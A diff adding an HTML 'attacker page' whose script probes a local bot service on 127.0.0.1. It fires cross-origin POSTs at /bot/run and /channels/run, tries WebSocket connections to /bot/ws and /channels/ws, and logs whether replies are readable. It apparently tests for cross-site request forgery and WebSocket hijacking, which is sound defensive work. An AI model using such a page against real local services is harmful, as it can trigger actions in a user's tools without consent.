@@ -1,0 +1,6 @@
+<!doctype html><title>attacker page</title><pre id=o></pre><script>
+const T="127.0.0.1:PORT",o=document.getElementById("o"),log=s=>o.textContent+=s+"\n";
+const post=p=>fetch("http://"+T+p,{method:"POST",mode:"no-cors",body:"x"}).then(r=>log("POST "+p+" sent, answer "+r.type),e=>log("POST "+p+" "+e));
+const ws=p=>new Promise(d=>{const w=new WebSocket("ws://"+T+p);w.onopen=()=>w.send("hello from "+location.origin);w.onmessage=m=>{log("WS "+p+" page read: "+m.data);d()};w.onerror=()=>{log("WS "+p+" refused");d()}});
+(async()=>{log("page origin "+location.origin);await post("/bot/run");await post("/channels/run");await ws("/bot/ws");await ws("/channels/ws");log("done")})();
+</script>
